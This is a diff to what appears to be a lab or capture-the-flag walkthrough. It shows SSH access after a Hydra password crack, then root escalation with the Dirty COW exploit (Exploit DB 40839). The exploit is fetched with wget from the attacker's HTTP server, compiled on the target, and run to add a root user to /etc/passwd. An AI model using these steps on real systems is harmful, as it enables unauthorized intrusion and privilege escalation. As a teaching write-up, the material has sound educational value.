@@ -56,7 +56,38 @@ To attempt to crack samwise's password, we'll be using Hydra to check the passwo
 
 ![image](https://user-images.githubusercontent.com/43732437/155242257-2f37d38e-bcb0-4996-b654-df25dcf77cca.png)
 
+Success! Hydra was able to find the correct password for the samwise account in the password list I created. Now, we can access the system via SSH because we know that SSH is running on the target system because of our recon earlier.
 
+![image](https://user-images.githubusercontent.com/43732437/155614059-1776c204-6947-4375-b39c-7e7a8c179f53.png)
+
+We've successfully accessed the target system with a valid account. The only thing left to do is elevate ourselves to have root privileges.
+
+### Final Step: Elevate to Root
+For this step, we will again have to find a vulnerability to gain root access. To do this, we'll be searching for a vulnerability on Exploit DB according to the version of linux that is running on the target machine. First, I'm going to search the Exploit DB files to find a vulnerability for the appropriate version of Linux (Kernel 2.6). We are greeted with a long list of matching vulnerabilities, but I am going to focus in on one in particular:
+
+![image](https://user-images.githubusercontent.com/43732437/155614708-6a1f8b0b-4a62-4122-b134-7073441386fb.png)
+
+Now that I've identified the vulnerability I'd like to use I'm going to pull down the code to my system:
+
+`searchsploit -m 40839`
+
+After this I will have a file called "40839.c". The next task is to get this file onto the target's system, which shouldn't be a challenge since we have access. I'm going to start a simple Python HTTP server on my home system that the file can be pulled from on the target.
+
+`python3 -m http.server 8087`
+
+This command starts the server on port 8087. Next, on the target system I'm going to use wget to pull down 40839.c from my the server. 
+
+`wget http://10.0.99.113:8087/40839.c`
+
+This will pull the file down onto the targets computer. The last step before we can execute the file is to compile it on the target system. I used this command to compile:
+
+`gcc 40839.c -o dirtycow -lpthread -lcrypt`
+
+The purpose of the "-lpthread" and "-lcrypt" is to ensure that packages needed for the executable to run are present. If we tried to compile without these options there would be errors and the program would not compile. Now that this is complete, we are left with an executable file called "dirtycow." 
+
+Finally, we will run the file using `./dirtycow`. After running, we will be asked to set a new password for the root user that the script is going to create. After entering the password of your choosing, there will be a wait of around 2 minutes for it to finish running. 
+
+When completed, the first step to check if the script was successful is checking the /etc/passwd file to see if a new user was created. With this particular script, the new user should be called "firefart". Once this has been confirmed, use the command `su - firefart` to login to the new account. You will be prompted to enter the password you chose and once logged in you will have root access to the system.
 
 
 
